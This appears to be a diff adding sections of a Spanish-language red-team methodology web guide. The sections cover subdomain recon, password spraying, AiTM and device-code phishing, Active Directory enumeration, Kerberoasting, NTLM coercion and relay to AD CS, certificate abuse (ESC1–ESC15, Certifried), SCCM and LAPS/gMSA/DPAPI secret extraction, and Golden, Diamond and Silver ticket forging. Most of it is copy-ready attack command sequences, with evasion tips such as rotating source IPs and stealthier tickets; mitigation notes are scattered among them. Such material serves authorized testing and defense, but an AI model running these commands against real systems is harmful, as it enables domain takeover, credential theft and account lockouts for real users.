+              <button class="copy-btn" type="button">Copiar</button>
+            </div>
+            <pre class="code-block"># 1. Enumeración pasiva de subdominios (configurar APIs en ~/.config/subfinder/provider-config.yaml)
+subfinder -d {{DOMAIN}} -all -recursive -o subs.txt
+
+# 2. Descubrimiento rápido de puertos abiertos sobre los subdominios resueltos
+naabu -list subs.txt -top-ports 100 -rate 1000 -o live_ports.txt
+
+# 3. Fingerprinting HTTP/S: título, tecnologías, servidor web, códigos de estado y CDN
+cat subs.txt | httpx -title -tech-detect -status-code -web-server -cdn -o web_inventory.txt
+cat subs.txt | httpx -silent -o alive_urls.txt
+
+# 4. Escaneo dirigido de exposiciones, paneles por defecto y CVEs críticos
+nuclei -l alive_urls.txt -t exposures/,misconfiguration/,default-logins/ -severity medium,high,critical -o nuclei_findings.txt</pre>
+          </div>
+
+          <div class="code-card">
+            <div class="code-header">
+              <span class="code-label"><span class="code-lang">BASH</span> Fuzzing de directorios/APIs, Nmap táctico y auditoría de secretos Git</span>
+              <button class="copy-btn" type="button">Copiar</button>
+            </div>
+            <pre class="code-block"># Descubrimiento de rutas ocultas y endpoints con FFUF (filtrando 403/404)
+ffuf -u https://{{DOMAIN}}/FUZZ -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt -e .json,.bak,.env,.yml -fc 403,404 -t 40
+
+# Nmap: escaneo selectivo sin ping ICMP, detección de versiones y scripts seguros
+nmap -sS -sV -Pn -T3 --top-ports 1000 --open {{TARGET_IP}} -oA nmap_initial
+
+# Auditoría de credenciales o API keys expuestas en repositorios Git
+trufflehog git https://github.com/org/repo --only-verified
+gitleaks detect --source ./repo-local -v</pre>
+          </div>
+        </section>
+
+        <!-- SECTION 07: INITIAL ACCESS & PHISHING -->
+        <section class="guide-section" id="sec-initial">
+          <div class="section-header">
+            <div>
+              <span class="section-tag">Sección 07 // Rompiendo el Perímetro Humano y Lógico</span>
+              <h2>Acceso Inicial, Phishing AiTM &amp; Spraying</h2>
+            </div>
+            <span class="badge badge-red">T1566 / T1078 / T1621</span>
+          </div>
+
+          <p>
+            El acceso inicial es la transición más crítica y menos reversible: un error aquí (bloqueo masivo de cuentas, payload quemado, dominio reportado) puede delatar toda la operación. En entornos con MFA generalizado, los vectores modernos ya no roban solo contraseñas, sino <strong>sesiones</strong> (cookies/tokens) mediante <strong>Adversary-in-the-Middle (AiTM)</strong>.
+          </p>
+
+          <h3 id="sub-spraying">1. Password Spraying con Conciencia de Bloqueo</h3>
+          <div class="callout danger">
+            <span class="callout-title">Edge case: el reloj de bloqueo (lockout observation window)</span>
+            Antes de cualquier spray, obtén la política: <code>Lockout Threshold</code>, <code>Observation Window</code> y <code>Reset Counter</code>. Regla segura: <strong>(intentos permitidos − 1) por cuenta y por ventana</strong>. Casos poco convencionales: políticas <em>granulares</em> (PSO) distintas por grupo, <em>smart lockout</em> de Entra ID (que distingue por IP/ubicación y puede no contar intentos desde IPs conocidas), y cuentas de servicio con política diferente. Un solo fallo por encima del umbral bloquea usuarios reales y es un incidente de disponibilidad.
+          </div>
+          <div class="code-card">
+            <div class="code-header">
+              <span class="code-label"><span class="code-lang">BASH</span> Enumeración de usuarios + spray low-and-slow (on-prem y Entra ID)</span>
+              <button class="copy-btn" type="button">Copiar</button>
+            </div>
+            <pre class="code-block"># 1. Obtener política de bloqueo ANTES de nada (requiere credencial válida mínima)
+nxc smb {{DC_IP}} -u '{{USER}}' -p '{{PASS}}' --pass-pol
+
+# 2. Enumerar usuarios válidos vía Kerberos (silencioso, sin 4625)
+kerbrute userenum -d {{DOMAIN}} --dc {{DC_IP}} users.txt
+
+# 3. Spray on-prem: UNA contraseña contra todos, respetando ventana (--continue-on-success off)
+nxc smb {{DC_IP}} -u users.txt -p 'Otono2025!' --no-bruteforce --continue-on-success
+
+# 4. Spray contra Entra ID / M365 (cuidado con Smart Lockout y Conditional Access)
+#    Herramientas: TREVORspray / MSOLSpray. Rota IPs de origen y espacia en horas.
+trevorspray -u users.txt -p 'Otono2025!' --url https://login.microsoftonline.com</pre>
+          </div>
+
+          <h3 id="sub-aitm">2. Phishing Adversary-in-the-Middle (bypass de MFA)</h3>
+          <p style="font-size:0.9rem;color:var(--text-secondary);">
+            Un proxy inverso (<strong>Evilginx2</strong>) se interpone entre la víctima y el IdP real: la víctima introduce credenciales y completa el MFA contra el portal auténtico, mientras el operador captura la <strong>cookie de sesión</strong> ya autenticada. Evade MFA basado en app/SMS/OTP (no evade FIDO2/passkeys con binding de origen, que es precisamente lo que el ejercicio valida).
+          </p>
+          <div class="arch-flow">
+            <div class="arch-node"><strong>Víctima</strong><small>Clic en lure autorizado</small></div>
+            <span class="arch-arrow">→</span>
+            <div class="arch-node"><strong>Evilginx2</strong><small>Reverse proxy · Phishlet</small></div>
+            <span class="arch-arrow">↔</span>
+            <div class="arch-node"><strong>IdP real</strong><small>Entra ID / Okta</small></div>
+            <span class="arch-arrow">→</span>
+            <div class="arch-node"><strong>Operador</strong><small>Captura cookie de sesión</small></div>
+          </div>
+
+          <h3 id="sub-devicecode">3. Casuística poco convencional: Device Code Phishing</h3>
+          <div class="code-card">
+            <div class="code-header">
+              <span class="code-label"><span class="code-lang">OAUTH / ENTRA</span> Device Code Flow — phishing sin dominio falso ni captura de contraseña</span>
+              <button class="copy-btn" type="button">Copiar</button>
+            </div>
+            <pre class="code-block"># El operador solicita un device code legítimo a Microsoft; la víctima lo introduce
+# en el portal REAL (microsoft.com/devicelogin). No hay sitio falso ni TLS sospechoso.
+# El token resultante (incluido refresh) queda en manos del operador: evade muchos
+# controles de Conditional Access basados en dominio/URL.
+
+# Solicitar device code (AADInternals / TokenTactics / GraphRunner)
+Get-AADIntAccessTokenForMSGraph -UseDeviceCodeFlow
+
+# Tras introducir el usuario el código -> se obtiene access_token + refresh_token
+# El refresh_token permite pivotar a otros recursos (Graph, Azure, Teams, Outlook).
+Invoke-RefreshToMSGraphToken -domain {{DOMAIN}} -refreshToken $rt
+
+# Mitigación a reportar: bloquear device code flow por Conditional Access donde no se use.</pre>
+          </div>
+
+          <div class="callout tip">
+            <span class="callout-title">Otros vectores perimetrales a valorar</span>
+            <strong>Exploit public-facing (T1190):</strong> Citrix/NetScaler, VPN SSL (Ivanti, Fortinet), Exchange/OWA, dispositivos edge con CVE reciente. <strong>Valid Accounts (T1078):</strong> credential stuffing con combos filtrados. <strong>MFA Fatigue (T1621):</strong> push bombing hasta que la víctima acepta (mide si hay number matching). <strong>Supply chain / terceros</strong> y <strong>acceso físico</strong> (badge cloning, drop de dispositivos) cuando el alcance los incluye.
+          </div>
+        </section>
+
+        <!-- SECTION 08: ACTIVE DIRECTORY & KERBEROS -->
+        <section class="guide-section" id="sec-ad">
+          <div class="section-header">
+            <div>
+              <span class="section-tag">Sección 08 // Infraestructura Windows Corporativa</span>
+              <h2>Active Directory, NetExec, BloodHound &amp; Kerberos</h2>
+            </div>
+            <span class="badge badge-red">Identidad &amp; Tier 0</span>
+          </div>
+
+          <p>
+            En entornos corporativos, el dominio de Active Directory suele ser el camino principal hacia los activos críticos (<em>Tier 0</em>). La metodología combina enumeración de bajo perfil (LDAP/Kerberos), análisis de grafos de permisos (<strong>BloodHound</strong>) y validación de debilidades en Kerberos o ACLs.
+          </p>
+
+          <h3 id="sub-ad-enum">1. Enumeración con NetExec (nxc), Kerbrute &amp; BloodHound</h3>
+          <div class="code-card">
+            <div class="code-header">
+              <span class="code-label"><span class="code-lang">BASH</span> NetExec (nxc): SMB, LDAP, políticas de contraseña y recolección BloodHound</span>
+              <button class="copy-btn" type="button">Copiar</button>
+            </div>
+            <pre class="code-block"># Comprobar hosts SMB y verificar si SMB Signing está deshabilitado (requisito para NTLM Relay)
+nxc smb {{TARGET_IP}}/24 --gen-relay-list relay_targets.txt
+
+# Validar credenciales, enumerar shares y política de contraseñas (OPSEC: revisar umbral de bloqueo primero)
+nxc smb {{DC_IP}} -u '{{USER}}' -p '{{PASS}}' --pass-pol
+nxc smb {{TARGET_IP}}/24 -u '{{USER}}' -p '{{PASS}}' --shares
+
+# Enumeración de usuarios válidos mediante Kerberos AS-REQ (sin generar Event ID 4625 de SMB)
+kerbrute userenum -d {{DOMAIN}} --dc {{DC_IP}} users.txt
+
+# Recolección de grafo Active Directory con NetExec o bloodhound-python
+nxc ldap {{DC_IP}} -u '{{USER}}' -p '{{PASS}}' --bloodhound --collection All
+bloodhound-python -u '{{USER}}' -p '{{PASS}}' -d {{DOMAIN}} -dc {{DC_IP}} -ns {{DC_IP}} -c All</pre>
+          </div>
+
+          <div class="code-card">
+            <div class="code-header">
+              <span class="code-label"><span class="code-lang">POWERVIEW / CYPHER</span> Consultas clave en BloodHound y SharpHound sigiloso</span>
+              <button class="copy-btn" type="button">Copiar</button>
+            </div>
+            <pre class="code-block"># Recolección selectiva en Windows evitando escaneo masivo de sesiones en equipos
+.\SharpHound.exe -c Group,LocalAdmin,ACL,Trusts,ObjectProps
+
+# --- Consultas Cypher útiles en BloodHound CE / Neo4j ---
+# 1. Usuarios con derechos de escritura/control hacia grupos privilegiados o Tier 0
+MATCH p=shortestPath((u:User)-[:GenericAll|WriteDacl|WriteOwner|ForceChangePassword|AddMember*1..4]->(g:Group {highvalue:true})) RETURN p
+
+# 2. Cuentas Kerberoastables con ruta directa hacia Domain Admins
+MATCH p=shortestPath((u:User {hasspn:true})-[*1..]->(g:Group)) WHERE g.name STARTS WITH "DOMAIN ADMINS" RETURN p</pre>
+          </div>
+
+          <h3 id="sub-kerberos">2. Auditoría de Kerberos: Kerberoasting, AS-REP &amp; Delegación</h3>
+          <div class="tabs-container">
+            <div class="tabs-bar">
+              <button class="tab-btn active" type="button" data-tab="tab-kerb-roast">Kerberoasting &amp; AS-REP</button>
+              <button class="tab-btn" type="button" data-tab="tab-kerb-deleg">Delegación (Unconstrained / S4U / RBCD)</button>
+            </div>
+
+            <div class="tab-panel active" id="tab-kerb-roast">
+              <p style="font-size:0.9rem;color:var(--text-secondary);">
+                <strong>Kerberoasting (T1558.003):</strong> Cualquier usuario autenticado puede solicitar un Ticket de Servicio (TGS) para cuentas con un <code>servicePrincipalName</code> (SPN). Si la cuenta usa una contraseña débil y cifrado RC4, el ticket puede auditarse offline. <strong>AS-REP Roasting (T1558.004):</strong> Afecta a cuentas con <em>"Do not require Kerberos preauthentication"</em> habilitado.
+              </p>
+              <div class="code-card">
+                <div class="code-header">
+                  <span class="code-label"><span class="code-lang">IMPACKET / RUBEUS</span> Auditoría de SPNs y cuentas sin Pre-Auth</span>
+                  <button class="copy-btn" type="button">Copiar</button>
+                </div>
+                <pre class="code-block"># Linux (Impacket) - Solicitar TGS de cuentas con SPN
+impacket-GetUserSPNs {{DOMAIN}}/{{USER}}:'{{PASS}}' -dc-ip {{DC_IP}} -request -outputfile tgs_hashes.txt
+
+# Linux (Impacket) - Enumerar y extraer AS-REP sin contraseña previa (usando lista de usuarios)
+impacket-GetNPUsers {{DOMAIN}}/ -dc-ip {{DC_IP}} -usersfile users.txt -format hashcat -outputfile asrep_hashes.txt
+
+# Windows (Rubeus) - Solicitud selectiva sobre un usuario concreto (mejor OPSEC)
+Rubeus.exe kerberoast /user:svc_sql /format:hashcat /nowrap
+Rubeus.exe asreproast /format:hashcat /outfile:asrep.txt
+
+# Auditoría offline de fortaleza con Hashcat
+hashcat -m 13100 tgs_hashes.txt wordlist.txt -r rules/best64.rule
+hashcat -m 18200 asrep_hashes.txt wordlist.txt</pre>
+              </div>
+            </div>
+
+            <div class="tab-panel" id="tab-kerb-deleg">
+              <p style="font-size:0.9rem;color:var(--text-secondary);">
+                La delegación Kerberos mal configurada permite la suplantación de identidades entre servicios: <strong>Unconstrained</strong> (cachea TGTs en memoria), <strong>Constrained (S4U2Self + S4U2Proxy)</strong> (restringida a SPNs autorizados) y <strong>RBCD</strong> (<code>msDS-AllowedToActOnBehalfOfOtherIdentity</code> controlado desde el recurso destino).
+              </p>
+              <div class="code-card">
+                <div class="code-header">
+                  <span class="code-label"><span class="code-lang">IMPACKET / RUBEUS</span> Enumeración y validación de Delegación</span>
+                  <button class="copy-btn" type="button">Copiar</button>
+                </div>
+                <pre class="code-block"># Enumerar todo tipo de delegaciones en el dominio (Unconstrained, Constrained, RBCD)
+impacket-findDelegation {{DOMAIN}}/{{USER}}:'{{PASS}}' -dc-ip {{DC_IP}}
+
+# Constrained Delegation (S4U): obtener TGS suplantando usuario hacia el SPN permitido
+impacket-getST -dc-ip {{DC_IP}} -spn cifs/srv01.{{DOMAIN}} -impersonate Administrator {{DOMAIN}}/svc_deleg:'{{PASS}}'
+export KRB5CCNAME=Administrator.ccache
+impacket-smbclient srv01.{{DOMAIN}} -k -no-pass
+
+# Rubeus (Windows) - S4U con inyección en sesión actual (/ptt)
+Rubeus.exe s4u /user:svc_deleg$ /aes256:&lt;AES_KEY&gt; /impersonateuser:Administrator /service:cifs/srv01.{{DOMAIN}} /ptt</pre>
+              </div>
+            </div>
+          </div>
+        </section>
+
+        <!-- SECTION 09: COERCION & NTLM RELAY -->
+        <section class="guide-section" id="sec-coercion">
+          <div class="section-header">
+            <div>
+              <span class="section-tag">Sección 09 // Autenticación Forzada &amp; Retransmisión</span>
+              <h2>Coerción de Autenticación &amp; NTLM Relay</h2>
+            </div>
+            <span class="badge badge-red">T1557 / MS-EFSR / MS-RPRN</span>
+          </div>
+
+          <p>
+            Cuando NTLM sigue habilitado y la firma (SMB/LDAP) o la protección de canal (EPA) faltan, un operador puede <strong>forzar</strong> a un host —incluido un Domain Controller— a autenticarse contra un servidor controlado (<em>coerción</em>) y <strong>retransmitir</strong> esa autenticación hacia otro servicio (<em>relay</em>). Es una de las rutas a Tier 0 más frecuentes y no requiere crackear ninguna contraseña.
+          </p>
+
+          <h3>Vectores de Coerción (forzar NTLM de cuentas de máquina)</h3>
+          <div class="table-wrap">
+            <table>
+              <thead>
+                <tr><th>Técnica</th><th>Protocolo (MS-*)</th><th>Disparador / Requisito</th><th>Uso ofensivo</th></tr>
+              </thead>
+              <tbody id="coercionTableBody"></tbody>
+            </table>
+          </div>
+
+          <h3 id="sub-relay-chains">Cadenas de Relay de alto impacto</h3>
+          <div class="card-grid">
+            <div class="card">
+              <div class="card-header"><h4 class="card-title">Coerción → AD CS (ESC8)</h4><span class="badge badge-red">DC Takeover</span></div>
+              <p style="font-size:0.86rem;color:var(--text-secondary);margin:0;">Fuerza al DC (PetitPotam) a autenticar y relaya a Web Enrollment HTTP. Obtienes un certificado de la cuenta de máquina del DC → TGT → DCSync. La cadena clásica de dominio comprometido.</p>
+            </div>
+            <div class="card">
+              <div class="card-header"><h4 class="card-title">mitm6 → LDAP (RBCD)</h4><span class="badge badge-amber">IPv6</span></div>
+              <p style="font-size:0.86rem;color:var(--text-secondary);margin:0;">Envenena DHCPv6/DNS IPv6 y relaya a LDAP(S) configurando Resource-Based Constrained Delegation sobre un equipo víctima, permitiendo suplantar a cualquier usuario en él.</p>
+            </div>
+            <div class="card">
+              <div class="card-header"><h4 class="card-title">Coerción → LDAP (Shadow Creds)</h4><span class="badge badge-purple">KeyCredentialLink</span></div>
+              <p style="font-size:0.86rem;color:var(--text-secondary);margin:0;">Relay a LDAP con <code>--shadow-credentials</code> escribe en msDS-KeyCredentialLink del objeto, dando autenticación PKINIT persistente sin tocar su contraseña.</p>
+            </div>
+          </div>
+
+          <div class="code-card">
+            <div class="code-header">
+              <span class="code-label"><span class="code-lang">IMPACKET / COERCER</span> Cadena PetitPotam → AD CS (ESC8) y mitm6 → RBCD</span>
+              <button class="copy-btn" type="button">Copiar</button>
+            </div>
+            <pre class="code-block"># --- Cadena 1: PetitPotam -> Web Enrollment (ESC8) -> cert del DC ---
+# Terminal A: relay de autenticación entrante hacia el endpoint HTTP de la CA
+impacket-ntlmrelayx -t http://ca01.{{DOMAIN}}/certsrv/certfnsh.asp -smb2support --adcs --template DomainController
+
+# Terminal B: coaccionar al DC para que autentique contra nuestro relay
+coercer coerce -u '{{USER}}' -p '{{PASS}}' -d {{DOMAIN}} -t {{DC_IP}} -l {{LHOST}}
+# (equivalente clásico) python3 PetitPotam.py {{LHOST}} {{DC_IP}}
+
+# Con el .pfx del DC: PKINIT -> TGT -> DCSync
+certipy auth -pfx dc01.pfx -dc-ip {{DC_IP}}
+
+# --- Cadena 2: mitm6 -> LDAP -> RBCD (sin coerción, envenenamiento IPv6) ---
+# Terminal A:
+impacket-ntlmrelayx -6 -t ldaps://{{DC_IP}} --delegate-access --no-dump --no-da
+# Terminal B:
+sudo mitm6 -d {{DOMAIN}} --ignore-nofqdn
+
+# Comprueba primero si SMB Signing esta off (requisito del relay a SMB)
+nxc smb {{TARGET_IP}}/24 --gen-relay-list relay_targets.txt</pre>
+          </div>
+
+          <div class="callout opsec">
+            <span class="callout-title">OPSEC &amp; mitigaciones a reportar</span>
+            La coerción (especialmente Coercer en bloque) es ruidosa a nivel RPC; úsala dirigida a un objetivo concreto. Mitigaciones clave: <strong>SMB Signing</strong> y <strong>LDAP Signing + Channel Binding</strong> obligatorios, <strong>EPA</strong> en Web Enrollment, deshabilitar NTLM donde sea posible, parchear el Spooler y aislar los endpoints de AD CS. Todo relay exitoso es un hallazgo de hardening de primer nivel.
+          </div>
+        </section>
+
+        <!-- SECTION 10: AD CS -->
+        <section class="guide-section" id="sec-adcs">
+          <div class="section-header">
+            <div>
+              <span class="section-tag">Sección 10 // Active Directory Certificate Services</span>
+              <h2>Auditoría de AD CS (Certipy &amp; ESC1–ESC16)</h2>
+            </div>
+            <span class="badge badge-purple">PKINIT / Identity</span>
+          </div>
+
+          <p>
+            <strong>AD CS</strong> es uno de los vectores de escalada a Domain Admin más frecuentes porque los certificados permiten autenticación Kerberos vía <strong>PKINIT</strong> (independiente de rotaciones de contraseña hasta que se revoque el certificado) y suelen quedar fuera del radar tradicional de monitoreo de contraseñas.
+          </p>
+
+          <div class="table-wrap">
+            <table>
+              <thead>
+                <tr>
+                  <th>Vector</th>
+                  <th>Causa Raíz / Mala Configuración</th>
+                  <th>Mitigación / Hardening</th>
+                </tr>
+              </thead>
+              <tbody>
+                <tr>
+                  <td><strong>ESC1</strong></td>
+                  <td>Plantilla permite <code>CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT</code> (SAN arbitrario) + Client Auth EKU + permisos de inscripción amplios.</td>
+                  <td>Deshabilitar SAN suministrado por usuario; exigir aprobación de CA Manager o eliminar permisos de Domain Users.</td>
+                </tr>
+                <tr>
+                  <td><strong>ESC4</strong></td>
+                  <td>ACLs débiles (WriteOwner / WriteDacl / WriteProperty) sobre la propia plantilla de certificado.</td>
+                  <td>Restringir modificación de plantillas únicamente a Enterprise/Domain Admins y PKI Admins.</td>
+                </tr>
+                <tr>
+                  <td><strong>ESC6 / ESC11</strong></td>
+                  <td>Flag <code>EDITF_ATTRIBUTESUBJECTALTNAME2</code> habilitado globalmente en la CA (ESC6) o RPC sin cifrado/EPA (ESC11).</td>
+                  <td>Deshabilitar flag SAN en la CA y exigir <code>IF_ENFORCEENCRYPTICERTREQUEST</code>.</td>
+                </tr>
+                <tr>
+                  <td><strong>ESC2 / ESC3</strong></td>
+                  <td>Plantilla con EKU <em>Any Purpose</em> o sin EKU (ESC2), o con EKU <em>Certificate Request Agent</em> que permite inscribir en nombre de otros (ESC3).</td>
+                  <td>Restringir EKUs al uso estrictamente necesario; limitar los permisos de enroll agent y exigir aprobación.</td>
+                </tr>
+                <tr>
+                  <td><strong>ESC8</strong></td>
+                  <td>Endpoint HTTP Web Enrollment (<code>/certsrv/</code>) sin HTTPS ni Extended Protection for Authentication (EPA) vulnerable a NTLM Relay.</td>
+                  <td>Desactivar Web Enrollment si no es necesario, forzar HTTPS + EPA y habilitar firma SMB/LDAP.</td>
+                </tr>
+                <tr>
+                  <td><strong>ESC9</strong></td>
+                  <td>Plantilla con la extensión de seguridad deshabilitada (<code>CT_FLAG_NO_SECURITY_EXTENSION</code>, sin szOID_NTDS_CA_SECURITY_EXT): el SID del solicitante no se embebe, habilitando abuso de mapeo por UPN.</td>
+                  <td>No deshabilitar la security extension; aplicar el modo <em>full enforcement</em> de mapeo de certificados (KB5014754).</td>
+                </tr>
+                <tr>
+                  <td><strong>ESC10</strong></td>
+                  <td>Mapeo débil de certificados en Schannel/registro (<code>CertificateMappingMethods</code> o <code>StrongCertificateBindingEnforcement=0</code>): permite autenticar como otro usuario tras ESC9 o cambio de UPN.</td>
+                  <td>Forzar <code>StrongCertificateBindingEnforcement=2</code> y revisar los valores de mapeo débil de Schannel.</td>
+                </tr>
+                <tr>
+                  <td><strong>ESC13</strong></td>
+                  <td>Plantilla vinculada a una <em>Issuance Policy</em> con <code>msDS-OIDToGroupLink</code> hacia un grupo privilegiado: el certificado concede la pertenencia implícita a ese grupo.</td>
+                  <td>Auditar los OID group links; no enlazar políticas de emisión a grupos privilegiados.</td>
+                </tr>
+                <tr>
+                  <td><strong>ESC15 (EKUwu)</strong></td>
+                  <td>Plantillas de esquema v1 donde el solicitante inyecta EKUs/políticas arbitrarias en la CSR (Application Policies), p. ej. añadiendo Client Authentication.</td>
+                  <td>Reemplazar plantillas de schema v1 por v2 endurecidas; restringir permisos de inscripción.</td>
+                </tr>
+              </tbody>
+            </table>
+          </div>
+
+          <div class="code-card">
+            <div class="code-header">
+              <span class="code-label"><span class="code-lang">CERTIPY</span> Enumeración, solicitud de certificado y autenticación PKINIT</span>
+              <button class="copy-btn" type="button">Copiar</button>
+            </div>
+            <pre class="code-block"># 1. Auditar CAs y plantillas vulnerables (ESC1 - ESC13)
+certipy find -u '{{USER}}@{{DOMAIN}}' -p '{{PASS}}' -dc-ip {{DC_IP}} -vulnerable -stdout
+
+# 2. Verificar plantilla ESC1 en laboratorio/entorno autorizado y obtener .pfx
+certipy req -u '{{USER}}@{{DOMAIN}}' -p '{{PASS}}' -ca 'CORP-CA01' -template 'VulnTemplate' -upn 'administrator@{{DOMAIN}}' -dc-ip {{DC_IP}}
+
+# 3. Autenticar con el certificado (.pfx) vía PKINIT para obtener TGT y NT hash
+certipy auth -pfx administrator.pfx -dc-ip {{DC_IP}}
+
+# 4. Auditoría ESC8: configurar relay HTTP hacia Web Enrollment cuando EPA/HTTPS faltan
+impacket-ntlmrelayx -t http://ca01.{{DOMAIN}}/certsrv/certfnsh.asp -smb2support --adcs</pre>
+          </div>
+        </section>
+
+        <!-- SECTION 11: MODERN AD ABUSE -->
+        <section class="guide-section" id="sec-admodern">
+          <div class="section-header">
+            <div>
+              <span class="section-tag">Sección 11 // Rutas de Identidad Modernas</span>
+              <h2>AD Moderno: Shadow Creds, SCCM, LAPS &amp; gMSA</h2>
+            </div>
+            <span class="badge badge-purple">Clean &amp; Persistent</span>
+          </div>
+
+          <p>
+            Más allá del Kerberoasting clásico, el abuso moderno de Active Directory se centra en <strong>primitivas de identidad</strong> de muy bajo ruido: escritura de atributos LDAP, abuso de servicios de gestión (SCCM) y lectura de secretos gestionados (LAPS/gMSA). Son rutas limpias que no tocan LSASS y que a menudo sobreviven a rotaciones de contraseña.
+          </p>
+
+          <div class="tabs-container">
+            <div class="tabs-bar">
+              <button class="tab-btn active" type="button" data-tab="tab-shadow">Shadow Creds &amp; Certifried</button>
+              <button class="tab-btn" type="button" data-tab="tab-sccm">SCCM / MECM</button>
+              <button class="tab-btn" type="button" data-tab="tab-managed">LAPS · gMSA · DPAPI Backup</button>
+              <button class="tab-btn" type="button" data-tab="tab-tickets">Golden / Diamond / Sapphire</button>
+            </div>
+
+            <div class="tab-panel active" id="tab-shadow">
+              <p style="font-size:0.9rem;color:var(--text-secondary);">
+                Con <code>GenericWrite/GenericAll</code> sobre un objeto puedes escribir su <code>msDS-KeyCredentialLink</code> (<strong>Shadow Credentials</strong>) y autenticar vía PKINIT, o explotar <strong>Certifried (CVE-2022-26923)</strong> manipulando el <code>dNSHostName</code> de una cuenta de máquina que controlas.
+              </p>
+              <div class="code-card">
+                <div class="code-header">
+                  <span class="code-label"><span class="code-lang">CERTIPY / PYWHISKER</span> Shadow Credentials y Certifried</span>
+                  <button class="copy-btn" type="button">Copiar</button>
+                </div>
+                <pre class="code-block"># Shadow Credentials: añadir clave a KeyCredentialLink y obtener NT hash vía PKINIT (UnPAC-the-hash)
+certipy shadow auto -u '{{USER}}@{{DOMAIN}}' -p '{{PASS}}' -dc-ip {{DC_IP}} -account 'victim$'
+
+# Alternativa manual con pyWhisker (requiere GenericWrite sobre el objeto)
+pywhisker -d {{DOMAIN}} -u '{{USER}}' -p '{{PASS}}' --target 'victim$' --action add
+
+# Certifried (CVE-2022-26923): abusar de una cuenta de máquina creada (MachineAccountQuota>0)
+certipy account create -u '{{USER}}@{{DOMAIN}}' -p '{{PASS}}' -dc-ip {{DC_IP}} -user 'evilpc' -dns dc01.{{DOMAIN}}
+certipy req -u 'evilpc$@{{DOMAIN}}' -p 'Pass123' -ca 'CORP-CA01' -template 'Machine'</pre>
+              </div>
+            </div>
+
+            <div class="tab-panel" id="tab-sccm">
+              <p style="font-size:0.9rem;color:var(--text-secondary);">
+                <strong>SCCM/MECM</strong> es un objetivo de altísimo valor: gestiona despliegues en toda la flota y maneja cuentas con privilegios amplios. Vectores: credenciales <strong>NAA (Network Access Account)</strong> recuperables, coerción/relay de la cuenta de máquina del <em>Management Point</em>, <strong>CMPivot</strong> para ejecución masiva y <strong>takeover del site (ELEVATE)</strong>.
+              </p>
+              <div class="code-card">
+                <div class="code-header">
+                  <span class="code-label"><span class="code-lang">SCCMHUNTER / SHARPSCCM</span> Enumeración y recuperación de credenciales</span>
+                  <button class="copy-btn" type="button">Copiar</button>
+                </div>
+                <pre class="code-block"># 1. Localizar infraestructura SCCM en el dominio (Management Point, Site Server, DP)
+python3 sccmhunter.py find -u '{{USER}}' -p '{{PASS}}' -d {{DOMAIN}} -dc-ip {{DC_IP}}
+
+# 2. Recuperar y descifrar credenciales NAA almacenadas en el cliente (DPAPI)
+SharpSCCM.exe local secrets -m wmi
+
+# 3. Takeover via relay de la cuenta de maquina del Management Point a MSSQL/LDAP
+#    (combinar con la coercion de la Seccion 09)
+python3 sccmhunter.py mssql -u '{{USER}}' -p '{{PASS}}' -d {{DOMAIN}} -dc-ip {{DC_IP}} -tu targetadmin</pre>
+              </div>
+            </div>
+
+            <div class="tab-panel" id="tab-managed">
+              <div class="code-card">
+                <div class="code-header">
+                  <span class="code-label"><span class="code-lang">NXC / IMPACKET</span> Secretos gestionados: LAPS, gMSA y clave de respaldo DPAPI</span>
+                  <button class="copy-btn" type="button">Copiar</button>
+                </div>
+                <pre class="code-block"># LAPS: leer la contraseña de admin local de equipos sobre los que se tiene el derecho delegado
+nxc ldap {{DC_IP}} -u '{{USER}}' -p '{{PASS}}' -M laps
+#   (legacy ms-Mcs-AdmPwd y nuevo Windows LAPS msLAPS-Password/EncryptedPassword)
+
+# gMSA: leer msDS-ManagedPassword (NT hash) con permisos de PrincipalsAllowedToRetrieve
+python3 gMSADumper.py -u '{{USER}}' -p '{{PASS}}' -d {{DOMAIN}}
+#   Offline desde el KDS Root Key -> GoldenGMSA (persistencia de dominio)
+
+# DPAPI domain backup key: con DA, extrae la clave maestra de respaldo del dominio
+#   y descifra CUALQUIER blob DPAPI de usuario del dominio de forma offline
+impacket-dpapi backupkeys --target-domain {{DOMAIN}} -u '{{USER}}' -p '{{PASS}}' -dc-ip {{DC_IP}}</pre>
+              </div>
+            </div>
+
+            <div class="tab-panel" id="tab-tickets">
+              <p style="font-size:0.9rem;color:var(--text-secondary);">
+                Forja de tickets Kerberos (requiere ya privilegios altos; se usa para <em>demostrar impacto</em> y persistencia, no como vía de entrada). <strong>Golden</strong> (krbtgt), <strong>Silver</strong> (clave de servicio), y los sigilosos <strong>Diamond</strong> (modifica un TGT legítimo) y <strong>Sapphire</strong> (usa un PAC real vía S4U) que evaden detecciones de PAC anómalo.
+              </p>
+              <div class="code-card">
+                <div class="code-header">
+                  <span class="code-label"><span class="code-lang">IMPACKET / RUBEUS</span> Forja de tickets (post-DA, demostración de impacto)</span>
+                  <button class="copy-btn" type="button">Copiar</button>
+                </div>
+                <pre class="code-block"># Golden Ticket (requiere hash krbtgt obtenido por DCSync) - detectable por PAC/tiempos anómalos
+impacket-ticketer -nthash &lt;KRBTGT_HASH&gt; -domain-sid &lt;SID&gt; -domain {{DOMAIN}} administrator
+
+# Diamond Ticket (Rubeus): parte de un TGT real y reescribe el PAC -> mucho más sigiloso
+Rubeus.exe diamond /krbkey:&lt;KRBTGT_AES&gt; /user:{{USER}} /password:'{{PASS}}' /enctype:aes /ticketuser:administrator
+
+# Silver Ticket: TGS forjado para UN servicio concreto (no toca el DC al usarse)
+impacket-ticketer -nthash &lt;SERVICE_HASH&gt; -domain-sid &lt;SID&gt; -domain {{DOMAIN}} -spn cifs/srv01.{{DOMAIN}} administrator</pre>
+              </div>
+            </div>
+          </div>
+        </section>
+
+        <!-- SECTION 12: CREDENCIALES & MOVIMIENTO LATERAL -->
+        <section class="guide-section" id="sec-lateral">
+          <div class="section-header">
+            <div>
+              <span class="section-tag">Sección 12 // Post-Explotación Controlada</span>
+              <h2>Acceso a Credenciales &amp; Movimiento Lateral</h2>
+            </div>
+            <span class="badge badge-red">WinRM / WMI / DCOM</span>
+          </div>
+
+          <h3 id="sub-cred-access">1. Auditoría de Credenciales en Sistemas Windows</h3>
+          <p>
+            Permite validar la eficacia de protecciones como <strong>Credential Guard</strong>, <strong>LSA Protection (RunAsPPL)</strong> y el almacenamiento seguro de secretos DPAPI. Cuando existen permisos administrativos locales o derechos de replicación DRS, herramientas como <code>secretsdump</code> o <code>lsassy</code> verifican la exposición real.
+          </p>
+
+          <div class="code-card">
+            <div class="code-header">
